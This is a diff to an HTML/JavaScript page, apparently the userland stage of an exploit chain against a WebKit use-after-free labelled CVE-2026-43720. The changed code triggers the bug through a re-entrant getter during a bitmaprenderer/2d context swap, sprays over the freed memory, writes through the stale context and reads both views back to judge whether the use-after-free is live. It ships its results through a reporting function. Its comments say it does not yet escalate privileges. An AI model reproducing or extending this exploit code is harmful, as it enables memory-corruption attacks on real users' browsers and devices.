@@ -51,19 +51,18 @@ a{color:#8ab4ff;text-decoration:none}
 <main id="scroll"><div id="log"></div></main>
 
 <script>
-/* 14.04 userland stage.
-   This is the half of the chain that is proven on hardware: the
-   bitmaprenderer / 2d context swap (CVE-2026-43720) leaves the first context
-   holding a stale backing store, which is the use-after-free the whole chain
-   is built on. This stage constructs that swap, sprays, and reports whether
-   the stale context is still live and writeable afterwards.
+/* 14.04 userland stage - bitmaprenderer / 2d context swap (CVE-2026-43720).
 
-   It does NOT escalate, and it cannot: the kernel write primitive is the part
-   that does not exist yet. What it produces is the verdict and the heap
-   readout that the kernel lane needs.
+   The swap leaves the first context holding a backing store the canvas no
+   longer owns. The stage builds that, sprays over the free, writes through the
+   stale context and then reads BOTH views back so the verdict rests on what
+   each one sees, not on the write merely not throwing.
 
-   touching a UAF can fault the renderer. if the page dies, that is the bug
-   doing its job - reopen and it will run again. */
+   Readback note: this WebKit has no ImageBitmapRenderingContext.transferToBitmap
+   (confirmed on hardware: "bmp.transferToImageBitmap is not a function"), so the
+   bitmap side is read through toDataURL + an Image decode instead.
+
+   It does not escalate. The kernel write does not exist yet. */
 
 var $ = function(i){ return document.getElementById(i) };
 var LOG = [];
@@ -79,6 +78,7 @@ function stage(tag,msg,kind){
 }
 function setState(k,t){ $('dot').className='dot '+(k||''); $('state').textContent=t }
 function cursor(){ var c=document.createElement('span'); c.className='cursor'; $('log').appendChild(c) }
+function kindOf(o){ try{ return Object.prototype.toString.call(o) }catch(e){ return '?' } }
 
 function ship(reason){
   if(ENDED) return; ENDED=true;
@@ -91,6 +91,25 @@ function ship(reason){
   }catch(e){}
 }
 
+/* read the pixel at (x,y) out of a canvas by serialising and decoding it */
+function pixelOf(canvas, x, y, cb){
+  var url;
+  try { url = canvas.toDataURL('image/png') } catch(e){ return cb('toDataURL: '+e) }
+  var img = new Image();
+  img.onload = function(){
+    try{
+      var o=document.createElement('canvas');
+      o.width=canvas.width; o.height=canvas.height;
+      var c=o.getContext('2d');
+      c.drawImage(img,0,0);
+      var d=c.getImageData(x,y,1,1).data;
+      cb(null, [d[0],d[1],d[2]], d[3]);
+    }catch(e){ cb('decode: '+e) }
+  };
+  img.onerror = function(){ cb('image decode failed') };
+  img.src = url;
+}
+
 stage('BOOT','stage=1404-userland-probe','dim');
 
 var cv=document.createElement('canvas');
@@ -98,14 +117,15 @@ cv.width=256; cv.height=256;
 
 var leak=null, fired=0, bmp=null;
 
-/* the re-entrancy: getContext('bitmaprenderer', opts) reads opts, and the
-   getter installs a 2d context on the same canvas while it is being read. */
 var opts={};
 try{
   Object.defineProperty(opts,'alpha',{
     get:function(){
       fired++;
-      try{ leak=cv.getContext('2d'); if(leak){ leak.lineWidth=1337; leak.globalAlpha=0.1337; } }catch(e){}
+      try{
+        leak=cv.getContext('2d');
+        if(leak){ leak.lineWidth=1337; leak.globalAlpha=0.1337; }
+      }catch(e){}
       return true;
     }
   });
@@ -115,16 +135,16 @@ stage('TRIGGER',"getContext('bitmaprenderer', options)",'dim');
 
 try{ bmp=cv.getContext('bitmaprenderer', opts) }catch(e){ stage('TRIGGER','EXCEPTION '+e,'bad') }
 
-stage('GETTER','fired='+fired+' leak='+(leak?'installed':'none')+
-      (leak?' lw=1337 ga=0.1337':''), leak?'ok':'warn');
-stage('BITMAP','bmp='+(bmp?'installed':'null'), bmp?'ok':'warn');
+stage('GETTER','fired='+fired+' leak='+(leak?'installed lw=1337 ga=0.1337':'none'), leak?'ok':'warn');
+stage('BITMAP','bmp='+(bmp?kindOf(bmp):'null')+
+      ' transferToImageBitmap='+(bmp?(typeof bmp.transferToImageBitmap):'n/a'), bmp?'ok':'warn');
 
 if(!bmp){
   stage('VERDICT','GUARDED no-bitmaprenderer-context','bad');
   setState('bad','guarded'); ship('14.04 guarded'); cursor();
 } else {
-
   var stale = leak || cv.getContext('2d');
+
   if(!stale){
     stage('VERDICT','GUARDED no-stale-context','bad');
     setState('bad','guarded'); ship('14.04 guarded'); cursor();
@@ -132,7 +152,6 @@ if(!bmp){
 
     stage('UAF','bmp-installed-after-2d stale-context-held','warn');
 
-    /* reclaim the freed backing store with page-sized allocations */
     var n=64, spray=[];
     try{
       for(var i=0;i<n;i++){
@@ -154,28 +173,44 @@ if(!bmp){
       stage('WRITE','FAIL '+e,'bad');
     }
 
-    if(wrote){
-      var same=false, px=null;
-      try{
-        var b=bmp.transferToImageBitmap();
-        var out=document.createElement('canvas'); out.width=256; out.height=256;
-        var o=out.getContext('2d');
-        o.drawImage(b,0,0);
-        var d=o.getImageData(128,128,1,1).data;
-        px=d[0]+','+d[1]+','+d[2];
-        same=(d[0]===0xAA&&d[1]===0xBB&&d[2]===0xCC);
-      }catch(e){ stage('READ','FAIL '+e,'bad') }
-
-      stage('READ','px='+(px||'none')+' matches-stale='+same, same?'ok':'dim');
-      stage('VERDICT','UAF-LIVE stale-context-writes-after-swap','warn');
-      setState('warn','uaf live');
-      ship('14.04 UAF live · kernel write still missing');
-    } else {
+    if(!wrote){
       stage('VERDICT','GUARDED write-was-refused','bad');
-      setState('bad','guarded');
-      ship('14.04 guarded');
+      setState('bad','guarded'); ship('14.04 guarded write refused'); cursor();
+    } else {
+
+      /* the stale context's own view */
+      var sp=null, serr=null;
+      try{
+        var d=stale.getImageData(128,128,1,1).data;
+        sp=[d[0],d[1],d[2]];
+        stage('READ-STALE','px='+sp.join(','),'dim');
+      }catch(e){ serr=String(e); stage('READ-STALE','FAIL '+serr,'bad') }
+
+      /* the canvas / bitmap side */
+      pixelOf(cv,128,128,function(err,cp){
+        if(err){ stage('READ-CANVAS','FAIL '+err,'bad') }
+        else   { stage('READ-CANVAS','px='+cp.join(','),'dim') }
+
+        var staleIsMark  = sp && sp[0]===0xAA && sp[1]===0xBB && sp[2]===0xCC;
+        var canvasIsMark = !err && cp[0]===0xAA && cp[1]===0xBB && cp[2]===0xCC;
+
+        var verdict, why, kind, state;
+        if(!sp){
+          verdict='STALE-DEAD'; why='stale-view-unreadable'; kind='bad'; state='dead';
+        } else if(staleIsMark && !canvasIsMark){
+          verdict='UAF-LIVE'; why='stale-and-canvas-views-diverge'; kind='warn'; state='uaf live';
+        } else if(staleIsMark && canvasIsMark){
+          verdict='SAME-BACKING'; why='both-views-read-own-write'; kind='bad'; state='guarded';
+        } else {
+          verdict='STALE-OTHER-MEMORY'; why='stale-reads-'+sp.join(','); kind='warn'; state='uaf partial';
+        }
+
+        stage('VERDICT',verdict+' '+why,kind);
+        setState(kind,state);
+        ship('14.04 '+verdict+' · kernel write still missing');
+        cursor();
+      });
     }
-    cursor();
   }
 }
 
